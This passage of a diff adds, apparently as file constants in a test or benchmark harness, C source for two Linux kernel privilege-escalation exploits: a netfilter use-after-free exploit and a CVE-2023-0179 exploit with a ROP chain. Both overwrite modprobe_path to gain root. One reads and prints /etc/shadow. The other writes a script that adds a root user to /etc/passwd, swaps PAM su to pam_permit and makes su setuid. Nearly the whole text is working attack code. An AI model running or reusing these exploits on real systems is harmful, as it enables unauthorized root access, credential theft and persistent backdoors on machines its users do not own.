+        struct nftnl_set_elem *set_elem = nftnl_set_elems_iter_next(set_elems_iter);
+        if (set_elem == NULL)
+            break;
+
+        nftnl_set_elem_expr_foreach(set_elem, pwn_read_dump_set_elem_cb_elem, set_elem);
+    }
+    nftnl_set_elems_iter_destroy(set_elems_iter);
+
+    nftnl_set_free(set);
+
+    return MNL_CB_OK;
+}
+
+
+static void pwn_read_dump_set_elem(struct mnl_socket *nl)
+{
+    uint32_t portid, seq;
+    int ret;
+
+    printf("pwn_read_dump_set_elem\n");
+
+    struct nftnl_set *set = NULL;
+
+    set = nftnl_set_alloc();
+    if (set == NULL) {
+        errx(1, "Cannot into nftnl_set_alloc()");
+    }
+
+    seq = time(NULL);
+    struct nlmsghdr *nlh = nftnl_nlmsg_build_hdr(
+        mnl_batch_buffer,
+        NFT_MSG_GETSETELEM,
+        NFPROTO_INET,
+        NLM_F_DUMP | NLM_F_ACK,
+        seq
+    );
+    nftnl_set_set_str(set, NFTNL_SET_NAME, pwn_dynset_set);
+    nftnl_set_set_str(set, NFTNL_SET_TABLE, "testfirewall");
+    nftnl_set_elems_nlmsg_build_payload(nlh, set);
+    nftnl_set_free(set);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, nlh, nlh->nlmsg_len) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+    while (ret > 0) {
+        ret = mnl_cb_run(mnl_batch_buffer, ret, seq, portid, pwn_read_dump_set_elem_cb, NULL);
+        if (ret <= 0)
+            break;
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static void pwn_write_new_obj(struct mnl_socket *nl, uint64_t addr)
+{
+    uint32_t portid, seq, table_seq;
+    int ret;
+
+    printf("pwn_write_new_obj %lx\n", addr);
+
+    seq = time(NULL);
+    struct mnl_nlmsg_batch *batch = mnl_nlmsg_batch_start(mnl_batch_buffer, mnl_batch_limit);
+
+    nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+    table_seq = seq;
+    mnl_nlmsg_batch_next(batch);
+
+    for (int spray = 0; spray < 0x40; ++ spray) {
+        char *obj_name;
+        asprintf(&obj_name, "write_obj_%04hx_", spray);
+
+        char obj_userdata[uaf_chunk_size];
+        memcpy(obj_userdata, uaf_obj_userdata, sizeof(obj_userdata));
+        * (uint64_t *) (obj_userdata + 0x68) = 0xffffffffffffffff;
+        * (uint64_t *) (obj_userdata + 0x78) = addr;
+
+        append_new_obj(batch, seq++, NFPROTO_INET, "testfirewall", obj_name, obj_userdata, sizeof(obj_userdata));
+    }
+
+    nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+    mnl_nlmsg_batch_next(batch);
+
+    portid = mnl_socket_get_portid(nl);
+
+    if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+                          mnl_nlmsg_batch_size(batch)) < 0) {
+        err(1, "Cannot into mnl_socket_sendto()");
+    }
+
+    mnl_nlmsg_batch_stop(batch);
+
+    while (table_seq + 1 != seq) {
+        ret = mnl_socket_recvfrom(nl, mnl_batch_buffer, mnl_batch_limit);
+        if (ret <= 0)
+            break;
+        ret = mnl_cb_run(mnl_batch_buffer, ret, table_seq, portid, NULL, NULL);
+        if (ret < 0)
+            break;
+        table_seq++;
+    }
+    if (ret == -1) {
+        err(1, "Cannot into mnl_socket_recvfrom()");
+    }
+}
+
+
+static int pwn_main()
+{
+    int res;
+
+    int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(1337);
+    addr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+
+    struct mnl_socket *nl = mnl_socket_open(NETLINK_NETFILTER);
+    if (nl == NULL) {
+        err(1, "Cannot into mnl_socket_open()");
+    }
+
+    if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0) {
+        err(1, "Cannot into mnl_socket_bind()");
+    }
+
+    memset(log_prefix, 'A', sizeof(log_prefix));
+    log_prefix[uaf_chunk_size - 2] = 0;
+
+    pwn_prepare(nl);
+
+    usleep(cfg_initial_usleep);
+
+    pwn_uaf_spray(nl);
+
+    pwn_delay_spray_set(nl);
+    uint64_t race_set_elem_key = 0;
+    while (race_set_elem_key < cfg_race_set_elem_count) {
+        pwn_delay_spray_set_elem(nl, &race_set_elem_key, cfg_race_set_elem_count);
+    }
+
+    pwn_uaf_trigger(nl);
+    usleep(cfg_race_lead_usleep);
+    pwn_uaf_race(nl);
+    usleep(cfg_race_lag_usleep);
+
+    pwn_uaf_new_obj(nl);
+    pwn_uaf_dump_rule(nl);
+
+    if (uaf_obj_serial < 0) {
+        return EAGAIN;
+    }
+
+    pwn_uaf_del_rule(nl);
+    usleep(cfg_reuse_usleep);
+
+    for (int i = 0; i < 0x40; ++ i) {
+        char message[1] = { i };
+        res = sendto(sock, message, sizeof(message), 0, (struct sockaddr *) &addr, sizeof(addr));
+        if (res != sizeof(message)) {
+            err(1, "Cannot into sendto()");
+        }
+    }
+
+    pwn_uaf_dump_obj(nl);
+
+    if (uaf_obj_userdata_valid != 1) {
+        return EAGAIN;
+    }
+
+    uint64_t nf_tables_va = * (uint64_t *) (uaf_obj_userdata + 0x50);
+    nf_tables_va -= cfg_nft_counter_ops;
+    printf("\nnf_tables_va=%lx\n\n", nf_tables_va);
+    if ((nf_tables_va & 0xfff) != 0) {
+        printf("\n[!] unexpected module base %lx != 0\n", (nf_tables_va & 0xfff));
+        return EAGAIN;
+    }
+
+    pwn_uaf_del_obj(nl, "uaf_obj_%04hx_", uaf_obj_serial);
+    usleep(cfg_reuse_usleep);
+
+    uint64_t read_addr = nf_tables_va + cfg_nft_counter_destroy + cfg_nft_counter_destroy_call_offset;
+    pwn_read_new_obj(nl, read_addr);
+
+    pwn_read_dump_set_elem(nl);
+
+    if (read_obj_serial < 0) {
+        return EAGAIN;
+    }
+
+    int64_t read_data = read_quota_consumed;
+    printf("\nread_data=%lx\n", read_data);
+    if ((read_data & cfg_nft_counter_destroy_call_mask) != cfg_nft_counter_destroy_call_check) {
+        printf("\n[!] code check failure %lx != %lx\n", (read_data & cfg_nft_counter_destroy_call_mask), cfg_nft_counter_destroy_call_check);
+        return EAGAIN;
+    }
+    read_data >>= 0x20;
+    read_data += (read_addr + 8);
+    uint64_t kernel_va = read_data - cfg_free_percpu;
+    printf("\nkernel_va=%lx\n\n", kernel_va);
+    if ((kernel_va & 0xfff) != 0) {
+        printf("\n[!] unexpected kernel base %lx != 0\n", (kernel_va & 0xfff));
+        return EAGAIN;
+    }
+
+    pwn_uaf_del_obj(nl, "read_obj_%04hx_", read_obj_serial);
+    usleep(cfg_reuse_usleep);
+
+    pwn_write_new_obj(nl, kernel_va + cfg_modprobe_path + 1);
+
+    char sbin[0x8000];
+    memcpy(sbin, uaf_obj_userdata + 0x14, 0x34);
+
+    /* "/tmp" - "sbin" */
+    int sbin_count = 33821116;
+    while (sbin_count != 0) {
+        sbin_count -= 0x1c;
+        size_t send_size = sbin_count;
+        if (send_size > sizeof(sbin))
+            send_size = sizeof(sbin) - 0x1c;
+        sbin_count -= send_size;
+        res = sendto(sock, sbin, send_size, 0, (struct sockaddr *) &addr, sizeof(addr));
+        if (res != send_size) {
+            err(1, "Cannot into sendto()");
+        }
+    }
+
+    return 0;
+}
+
+
+static void netdevice_up(char *name)
+{
+    int res;
+
+    int connection = socket(AF_INET, SOCK_STREAM, IPPROTO_IP);
+    if (connection == -1) {
+        err(1, "Cannot into socket()");
+    }
+
+    struct ifreq ifreq;
+    memset(&ifreq, 0, sizeof(ifreq));
+    snprintf(ifreq.ifr_name, IF_NAMESIZE, "%s", name);
+
+    res = ioctl(connection, SIOCGIFFLAGS, &ifreq);
+    if (res == -1) {
+        err(1, "Cannot into ioctl()");
+    }
+
+    ifreq.ifr_flags |= (IFF_UP | IFF_RUNNING);
+
+    res = ioctl(connection, SIOCSIFFLAGS, &ifreq);
+    if (res == -1) {
+        err(1, "Cannot into ioctl()");
+    }
+
+    res = close(connection);
+    if (res != 0) {
+        err(1, "Cannot into close()");
+    }
+}
+
+
+volatile int cpu_spinning = 1;
+
+
+static void pwn(size_t cpu_set_size, const cpu_set_t *cpu_set, int socketfd)
+{
+    int res;
+
+    res = sched_setaffinity(0, cpu_set_size, cpu_set);
+    if (res != 0) {
+        err(1, "Cannot into sched_setaffinity()");
+    }
+
+    printf("[*] Putting on seatbelts\n");
+    netdevice_up("lo");
+
+    int status = pwn_main();
+
+    printf("[*] Signaling status=%d to coordinator...\n", status);
+    res = write(socketfd, &status, sizeof(status));
+    if (res != sizeof(status)) {
+        err(1, "Cannot into write()");
+    }
+
+    while (cpu_spinning) {
+        usleep(60 * 1000 * 1000);
+    }
+}
+
+
+/****************************************************************************
+ *
+ * Coordinator
+ *
+ */
+
+
+static int clone_helper(void *ctx)
+{
+    jmp_buf *env = ctx;
+
+    longjmp(*env, 1);
+    err(1, "Cannot into pthread_attr_init()");
+    return 1;
+}
+
+
+__attribute__((noinline))
+static pid_t clone_with_longjmp(unsigned long flags, jmp_buf *env)
+{
+    char helper_stack_buffer[2 * PTHREAD_STACK_MIN + __BIGGEST_ALIGNMENT__];
+
+    uintptr_t helper_stack_addr = (uintptr_t) helper_stack_buffer;
+    helper_stack_addr += PTHREAD_STACK_MIN + __BIGGEST_ALIGNMENT__ - 1;
+    helper_stack_addr -= helper_stack_addr % __BIGGEST_ALIGNMENT__;
+    void *helper_stack = (void *) helper_stack_addr;
+
+    pid_t pid = clone(clone_helper, helper_stack, flags, env);
+    if (pid == -1) {
+        err(1, "Cannot into clone()");
+    }
+
+    return pid;
+}
+
+
+static void *cpu_spinning_loop(void *)
+{
+    while (cpu_spinning) {
+    }
+
+    return NULL;
+}
+
+
+static void thread_create_with_affinity(pthread_t *thread,
+    size_t cpu_set_size, const cpu_set_t *cpu_set,
+    void *(*start_routine) (void *), void *arg)
+{
+    pthread_attr_t attr;
+    int res;
+
+    res = pthread_attr_init(&attr);
+    if (res != 0) {
+        err(1, "Cannot into pthread_attr_init()");
+    }
+    res = pthread_attr_setaffinity_np(&attr, cpu_set_size, cpu_set);
+    if (res != 0) {
+        err(1, "Cannot into pthread_attr_setaffinity_np()");
+    }
+    res = pthread_create(thread, &attr, start_routine, arg);
+    if (res != 0) {
+        err(1, "Cannot into pthread_create()");
+    }
+    res = pthread_attr_destroy(&attr);
+    if (res != 0) {
+        err(1, "Cannot into pthread_attr_destroy()");
+    }
+}
+
+
+static void pwn_helper(size_t cpu_set_size, const cpu_set_t *cpu_set,
+    char *target_path, char *target_argv[], char *target_envp[])
+{
+    int res;
+
+    int socketfd[2];
+    res = socketpair(AF_UNIX, SOCK_STREAM, 0, socketfd);
+    if (res != 0) {
+        err(1, "Cannot into socketpair()");
+    }
+
+    pid_t pwn_pid = -1;
+    jmp_buf env;
+    if (setjmp(env) == 0) {
+        pwn_pid = clone_with_longjmp(CLONE_NEWNS | CLONE_NEWUSER | CLONE_NEWNET | SIGCHLD, &env);
+    }
+    else {
+        res = close(socketfd[0]);
+        if (res != 0) {
+            err(1, "Cannot into close()");
+        }
+
+        char buf[1];
+        res = read(socketfd[1], buf, sizeof(buf));
+        if (res != sizeof(buf)) {
+            err(1, "Cannot into read()");
+        }
+
+        printf("[*] Starting PWN Worker\n");
+        pwn(cpu_set_size, cpu_set, socketfd[1]);
+        err(1, "Unexpected return from exploit()");
+    }
+
+    res = close(socketfd[1]);
+    if (res != 0) {
+        err(1, "Cannot into close()");
+    }
+
+    umask(0022);
+
+    printf("[*] Creating \"/tmp/modprobe\"...\n");
+    char *modprobe_content;
+    res = asprintf(&modprobe_content, "#!/bin/sh\n\nchown 0:0 \"%s\"\nchmod 4555 \"%s\"\n",
+        target_path, target_path);
+    file_write("/tmp/modprobe", O_CREAT | O_WRONLY, 0755,
+        modprobe_content, res);
+
+    printf("[*] Creating \"/tmp/trigger\"...\n");
+    char trigger_content[4] = { 0xff, 0xff, 0xff, 0xff, };
+    file_write("/tmp/trigger", O_CREAT | O_WRONLY, 0755,
+        trigger_content, sizeof(trigger_content));
+
+    printf("[*] Updating setgroups...\n");
+    char *pwn_setgroups_path;
+    res = asprintf(&pwn_setgroups_path, "/proc/%d/setgroups", pwn_pid);
+    if (res == -1) {
+        err(1, "Cannot into asprintf()");
+    }
+    char *pwn_setgroups_content = "deny";
+    file_write(pwn_setgroups_path, O_WRONLY, 0,
+        pwn_setgroups_content, strlen(pwn_setgroups_content));
+
+    printf("[*] Updating uid_map...\n");
+    char *pwn_uid_map_path;
+    res = asprintf(&pwn_uid_map_path, "/proc/%d/uid_map", pwn_pid);
+    if (res == -1) {
+        err(1, "Cannot into asprintf()");
+    }
+    char *pwn_uid_map_content;
+    res = asprintf(&pwn_uid_map_content, "0 %d 1", getuid());
+    if (res == -1) {
+        err(1, "Cannot into asprintf()");
+    }
+    file_write(pwn_uid_map_path, O_WRONLY, 0,
+        pwn_uid_map_content, res);
+
+    printf("[*] Updating gid_map...\n");
+    char *pwn_gid_map_path;
+    res = asprintf(&pwn_gid_map_path, "/proc/%d/gid_map", pwn_pid);
+    if (res == -1) {
+        err(1, "Cannot into asprintf()");
+    }
+    char *pwn_gid_map_content;
+    res = asprintf(&pwn_gid_map_content, "0 %d 1", getgid());
+    if (res == -1) {
+        err(1, "Cannot into asprintf()");
+    }
+    file_write(pwn_gid_map_path, O_WRONLY, 0,
+        pwn_gid_map_content, res);
+
+    printf("[*] Signaling PWN Worker...\n");
+    char buf[1] = {};
+    res = write(socketfd[0], buf, sizeof(buf));
+    if (res != sizeof(buf)) {
+        err(1, "Cannot into write()");
+    }
+
+    printf("[*] Waiting for PWN Worker...\n");
+    int status = EFAULT;
+    res = read(socketfd[0], &status, sizeof(status));
+    if (res != sizeof(status)) {
+        err(1, "Cannot into read()");
+    }
+    printf("[*] Got status=%d from PWN Worker...\n", status);
+    if (status == EAGAIN) {
+        return;
+    }
+
+    printf("[*] Checking \"cat /proc/sys/kernel/modprobe\"...\n");
+    system("cat /proc/sys/kernel/modprobe");
+
+    system("/tmp/trigger");
+
+    res = execve(target_path, target_argv, target_envp);
+    err(1, "Cannot into execve()");
+}
+
+
+static void exploit(char *target_path, char *target_argv[], char *target_envp[])
+{
+    int cpu_alloc = 0x80;
+    cpu_set_t *cpu_set;
+    size_t cpu_set_size;
+    int res;
+
+    printf("[*] Netfilter UAF exploit\n\n");
+
+    cfg_load("profile");
+    cfg_print();
+
+    /* see https://github.com/linux-test-project/ltp/blob/master/testcases/kernel/syscalls/getcpu/getcpu01.c */
+    printf("[*] Checking for available CPUs...\n");
+    while (1) {
+        cpu_alloc <<= 1;
+        cpu_set = CPU_ALLOC(cpu_alloc);
+        if (cpu_set == NULL) {
+            err(1, "Cannot into CPU_ALLOC()");
+        }
+        cpu_set_size = CPU_ALLOC_SIZE(cpu_alloc);
+
+        CPU_ZERO_S(cpu_set_size, cpu_set);
+        res = sched_getaffinity(0, cpu_set_size, cpu_set);
+        printf("[*] sched_getaffinity() => %d %d\n", res, errno);
+        if (res == 0) {
+            break;
+        }
+        else if (errno != EINVAL) {
+            err(1, "Cannot into sched_getaffinity()");
+        }
+    }
+
+    cpu_set_t *cpu_affinity = CPU_ALLOC(cpu_alloc);
+    if (cpu_affinity == NULL) {
+        err(1, "Cannot into CPU_ALLOC()");
+    }
+    CPU_ZERO_S(cpu_set_size, cpu_affinity);
+
+    int pwn_cpu = -1;
+    for (int cpu = 0; cpu < cpu_set_size * 8; ++ cpu) {
+        if (CPU_ISSET_S(cpu, cpu_set_size, cpu_set)) {
+            if (pwn_cpu == -1) {
+                pwn_cpu = cpu;
+                printf("[*] Reserved CPU %d for PWN Worker\n", cpu);
+            }
+            else {
+                pthread_t thread;
+
+                CPU_SET_S(cpu, cpu_set_size, cpu_affinity);
+                thread_create_with_affinity(&thread,
+                    cpu_set_size,
+                    cpu_affinity,
+                    cpu_spinning_loop,
+                    NULL
+                );
+                CPU_CLR_S(cpu, cpu_set_size, cpu_affinity);
+                printf("[*] Started cpu_spinning_loop() on CPU %d\n", cpu);
+            }
+        }
+    }
+
+    CPU_SET_S(pwn_cpu, cpu_set_size, cpu_affinity);
+    for (int attempt = 0; attempt < 5; ++ attempt) {
+        pwn_helper(cpu_set_size, cpu_affinity, target_path, target_argv, target_envp);
+    }
+
+    printf("\n\n[*] No ROOT for you:-(\n[*] Please reboot the machine!\n\n");
+}
+
+
+int execve_with_setuid(char *target_argv[], char *target_envp[])
+{
+    int res;
+
+    printf("[*] Checking \"/etc/shadow\"...\n");
+    FILE *f = fopen("/etc/shadow", "rb");
+    if (f != NULL) {
+        char buf[0x1000];
+        size_t size = fread(buf, 1, sizeof(buf), f);
+        if (0 < size) {
+            fwrite(buf, 1, size, stdout);
+        }
+    }
+
+    uid_t euid = geteuid();
+    if (euid != 0) {
+        err(1, "Unexpected effective user id of the process");
+    }
+
+    res = setuid(0);
+    if (res != 0) {
+        err(1, "Cannot into setuid()");
+    }
+    res = setgid(0);
+    if (res != 0) {
+        err(1, "Cannot into setgid()");
+    }
+
+    printf("\n\n[*] You've Got ROOT:-)\n\n");
+
+    res = execve(target_argv[0], target_argv, target_envp);
+    err(1, "Cannot into execve()");
+}
+
+
+int main(int argc, char *argv[], char *envp[])
+{
+    setbuf(stdout, NULL);
+
+    if (3 <= argc) {
+        execve_with_setuid(argv + 2, envp);
+    }
+    else {
+        char *target_path;
+        if (2 <= argc) {
+            target_path = argv[1];
+        }
+        else {
+            target_path = realpath(argv[0], NULL);
+            if (target_path == NULL) {
+                err(1, "Cannot into realpath()");
+            }
+        }
+        char *target_argv[] = { "-", "-", "/bin/sh", NULL };
+        exploit(target_path, target_argv, envp);
+    }
+}
+'''
+
+CVE_2023_0179_FILES = {
+    'exploit.c': r'''#define _GNU_SOURCE
+#include <stdlib.h>
+#include <time.h>
+#include <string.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <stdint.h>
+#include <sys/types.h>
+#include <linux/netfilter.h>
+#include <linux/netfilter/nf_tables.h>
+#include <linux/netfilter/nfnetlink.h>
+#include <libmnl/libmnl.h>
+#include <libnftnl/table.h>
+#include <libnftnl/chain.h>
+#include <libnftnl/rule.h>
+#include <libnftnl/set.h>
+#include <libnftnl/expr.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+
+#include "exploit.h"
+#include "helpers.h"
+
+void split_struct(struct jumpstack_t s, char dest[][4])
+{
+    char* p = (char*) &s;
+    int i;
+    
+    for (i = 0; i < sizeof(s); i += 4) {
+        unsigned int x = *(unsigned int*) (p + i);
+        memcpy(dest[i/4], &x, 4);
+    }
+}
+
+struct jumpstack_t fill_jumpstack(unsigned long regs, unsigned long kaslr) 
+{
+    struct jumpstack_t jumpstack = {0};
+    jumpstack.init = 'A';
+    jumpstack.rule =  regs + 0xf0;
+    jumpstack.last_rule = 0xffffffffffffffff;
+    jumpstack.expr = regs + 0x100;
+    jumpstack.pivot = 0xffffffff810280ae + kaslr;
+    unsigned char pad[31] = "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA";
+    strcpy(jumpstack.pad, pad);
+    return jumpstack;
+}
+
+void get_4_bytes(unsigned long address, char* lsb, char* msb) 
+{
+    uint32_t address_32 = (uint32_t)(address >> 32);
+    for (int i = 0; i < 4; i++) {
+        lsb[i] = (address >> (i * 8)) & 0xff;
+        msb[i] = (address_32 >> (i * 8)) & 0xff;
+    }
+}
+
+int privesc()
+{
+    puts("[+] Returned to userland, setting up for fake modprobe");
+    // Password is just "needle"
+    system("cat>/tmp/windprobe<<'W'\n#!/bin/sh\necho 'needle:M6Jplzqa7rJp.:0:0:root:/root:/bin/sh' >> /etc/passwd\nsed -i 's/pam_rootok\\.so/pam_permit.so/' /etc/pam.d/su\nchmod 4755 /usr/bin/su /bin/su\nid > /tmp/.m71_proof\necho M71_ROOT_OK >> /tmp/.m71_proof\nW");
+    system("chmod +x /tmp/windprobe");
+
+    int fd = open("/tmp/dummy", O_RDWR | O_CREAT);
+    if (fd < 0) {
+        perror("[-] Trigger creation failed");
+        return -1;
+    }
+    char sig[] = "\xff\xff\xff\xff";
+    write(fd, sig, sizeof(sig));
+    close(fd);
+    chmod("/tmp/dummy", 0777);
+    execl("/tmp/dummy", "/tmp/dummy", (char *)NULL);
+    return 0;
+}
+
+int create_final_chain_rule(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq, uint8_t offset, uint8_t len, unsigned long regs, unsigned long instr)
+{
+    struct nftnl_rule* r = build_rule(table_name, chain_name, family, handle);
+
+    /*
+        For same-CPU runs, &regs won't change
+    */
+
+    // unsigned long reg0  = regs + 0x10;               // e.g. 0xffffc90000003af0; 0xffffc900000e0af0;
+    unsigned long kaslr =  instr - INSTR_BASE;          // change the instruction base address accordingly
+    unsigned char lsb[4] = {};
+    unsigned char msb[4] = {};
+    struct jumpstack_t jumpstack = fill_jumpstack(regs, kaslr);
+    char dest[16][4];
+    split_struct(jumpstack, dest);
+
+    /*
+    1. Prepare the jumpstack layout, saving space in the registers
+        &jumpstack[8].chain = 0xffffc90000003bf0 = reg0 + 0x100
+        the first field is the rule pointing 8 bytes before the expression address
+        the last field is the first gadget, a stack pivot to reg32_00
+
+    unsigned char *jumpstack[] =  {"A\xe8\x3b\x00", "\x00\x00\xc9\xff", "\xff\xff\xff\xff", "\xff\xff\xff\xff", "\xff\xf8\x3b\x00", "\x00\x00\xc9\xff", "\xff\x71\x45\x13", "\x81\xff\xff\xff", "\xff\x41\x41\x41", 
+       "AAAA", "AAAA", "AAAA", "AAAA", "AAAA","AAAA", "AAAA"};
+
+    unsigned char *jumpstack[] =  {"A\xe8\x0b\x0e", "\x00\x00\xc9\xff", "\xff\xff\xff\xff", "\xff\xff\xff\xff", "\xff\xf8\x0b\x0e", "\x00\x00\xc9\xff", "\xff\x71\x45\x13", "\x81\xff\xff\xff", "\xff\x41\x41\x41", 
+        "AAAA", "AAAA", "AAAA", "AAAA", "AAAA","AAAA", "AAAA"};
+    */
+
+    for (int reg = NFT_REG32_00; reg <= NFT_REG32_15; reg++) {
+       rule_add_immediate_data(r, reg, (void *) dest[reg - NFT_REG32_00], 4);
+    }
+
+    /*
+    2. Trigger overflow, overwriting the jumpstack
+    */
+    rule_add_payload(r, NFT_PAYLOAD_LL_HEADER, offset, len, NFT_REG32_15);
+
+    /*
+    3. ROP chain setup for Linux 6.1.6 with given .config, change accordingly
+        Gadgets:
+            0xffffffff810280ae: add rsp, 0x48 ; pop rbp ; pop r12 ; pop r13 ; ret   -> stack pivot, pops 0x60 bytes including rbp to reach REG32_00
+            0xffffffff8146bf20: pop rax; ret                                        -> save new modprobe path
+            0xffffffff8145cf29: pop rdi; ret                                        -> save modprobe_path address
+            0xffffffff81c9f50f: mov [rdi] rax ; ret                                 -> overwrite modprobe_path 
+            0xffffffff81d47331: pop rbp ; ret                                       -> restore rbp
+            0xffffffff815ab506: mov rsp, rbp ; pop rbp ; ret                        -> leave nft_do_chain
+        Static values:
+            0xffffffff81c2cfa1:                     instruction from TEXT returned by leak
+            0xffffffff82851520:                     modprobe_path
+            0x6e69772f706d742f:                     /tmp/windprobe
+            regs + 0x200:                           old rbp for nft_do_chain_netdev
+    */
+    unsigned long pop_rax_ret       = 0xffffffff8146bf20 + kaslr;
+    unsigned long local_path        = TMP_WINDPROBE;
+    unsigned long pop_rdi_ret       = 0xffffffff8145cf29 + kaslr;
+    unsigned long modprobe          = 0xffffffff82851520 + kaslr;
+    unsigned long mov_rdi_rax_ret   = 0xffffffff81c9f50f + kaslr;
+    unsigned long pop_rbp_ret       = 0xffffffff81d47331 + kaslr;
+    unsigned long old_rbp           = regs + 0x200;
+    unsigned long nft_hook_slow_ret = 0xffffffff815ab506 + kaslr;
+    
+    get_4_bytes(pop_rax_ret, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_00, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_01, (void *) msb, 4);
+
+    get_4_bytes(local_path, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_02, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_03, (void *) msb, 4);
+
+    get_4_bytes(pop_rdi_ret, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_04, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_05, (void *) msb, 4);
+
+    get_4_bytes(modprobe, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_06, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_07, (void *) msb, 4);
+
+    get_4_bytes(mov_rdi_rax_ret, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_08, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_09, (void *) msb, 4);
+
+    get_4_bytes(pop_rbp_ret, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_10, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_11, (void *) msb, 4);
+
+    get_4_bytes(old_rbp, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_12, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_13, (void *) msb, 4);
+
+    get_4_bytes(nft_hook_slow_ret, lsb, msb);
+    rule_add_immediate_data(r, NFT_REG32_14, (void *) lsb, 4);
+    rule_add_immediate_data(r, NFT_REG32_15, (void *) msb, 4);
+
+    // 3. Break from the regs verdict switch, going back to the corrupted previous chain
+    rule_add_immediate_verdict(r, NFT_CONTINUE, "final_chain");
+    
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWRULE | (NFT_TYPE_RULE << 8),
+        NLM_F_CREATE, family, (void**)&r, seq,
+        NULL
+    );
+}
+
+int create_jmp_chain_rule(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq)
+{
+    struct nftnl_rule* r = build_rule(table_name, chain_name, family, handle);
+    int i = atoi(chain_name);
+    i++;
+    char next_chain[5];
+    sprintf(next_chain, "%d", i);
+
+    if (i == 6) {
+        // stackptr has been aligned, jump to the overflow chain
+        rule_add_immediate_verdict(r, NFT_JUMP, "final_chain");
+    } else {
+        // Jump to the next jmp chain, incrementing stackptr
+        rule_add_immediate_verdict(r, NFT_JUMP, next_chain);
+    }
+
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWRULE | (NFT_TYPE_RULE << 8),
+        NLM_F_CREATE, family, (void**)&r, seq,
+        NULL
+    );
+}
+
+int create_base_chain_rule_pwn(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq)
+{
+    struct nftnl_rule* r = build_rule(table_name, chain_name, family, handle);
+    rule_add_immediate_verdict(r, NFT_JUMP, "0");
+
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWRULE | (NFT_TYPE_RULE << 8),
+        NLM_F_CREATE, family, (void**)&r, seq,
+        NULL
+    );
+}
+
+int create_base_chain_rule_leak(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq)
+{
+    struct nftnl_rule* r = build_rule(table_name, chain_name, family, handle);
+    
+    /* 
+        UDP filtering is not always possible since the datagram might not be delivered as we only receive broadcasts.
+        Still, this is where you can implement your own filtering logic
+
+    in_addr_t d_addr;
+    d_addr = inet_addr("192.168.123.123");
+    rule_add_payload(r, NFT_PAYLOAD_NETWORK_HEADER, offsetof(struct iphdr, daddr), sizeof(d_addr), 8);
+    rule_add_cmp(r, NFT_CMP_EQ, 8, &d_addr, sizeof d_addr);
+    */
+
+    rule_add_immediate_verdict(r, NFT_GOTO, "exploit_chain");
+
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWRULE | (NFT_TYPE_RULE << 8),
+        NLM_F_CREATE, family, (void**)&r, seq,
+        NULL
+    );
+}
+
+int create_exploit_chain_rule_leak(struct mnl_socket* nl, char* table_name, char* chain_name, uint16_t family, uint64_t* handle, int* seq, uint8_t offset, uint8_t len)
+{
+    struct nftnl_rule* r = build_rule(table_name, chain_name, family, handle);
+    
+    // 1. Register grooming to check whether they have been overwritten
+    char *keys[8];
+    char *values[8];
+    for (int i = 0; i < 8; i++) {
+        keys[i] = "\xff\xff\xff\xff";
+        values[i] = "\xff\xff\xff\xff";
+    }
+    for (unsigned int keyreg = NFT_REG32_00; keyreg <= NFT_REG32_07; keyreg++) {
+        rule_add_immediate_data(r, keyreg, (void *) keys[keyreg - NFT_REG32_00], 4);
+    }
+    for (unsigned int datareg = NFT_REG32_09; datareg <= NFT_REG32_15; datareg++) {
+        rule_add_immediate_data(r, datareg, (void *) values[datareg - NFT_REG32_09], 4);
+    }
+
+    // 2. Trigger overflow and overwrite registers
+    rule_add_payload(r, NFT_PAYLOAD_LL_HEADER, offset, len, NFT_REG32_00);
+
+    /*
+    3. Copy useful registers to set
+        Other Linux kernels may leak addresses inside different registers, you should try them all in that case
+
+    for (int keyreg = NFT_REG32_00, datareg = NFT_REG32_08; keyreg <= NFT_REG32_07, datareg <= NFT_REG32_15; datareg++, keyreg++) {
+        rule_add_dynset(r, "myset12", keyreg, datareg);
+    }
+    */
+    rule_add_dynset(r, "myset12", NFT_REG32_10, NFT_REG32_11);
+    rule_add_dynset(r, "myset12", NFT_REG32_14, NFT_REG32_15);
+
+    return send_batch_request(
+        nl,
+        NFT_MSG_NEWRULE | (NFT_TYPE_RULE << 8),
+        NLM_F_CREATE, family, (void**)&r, seq,
+        NULL
+    );
+}
+
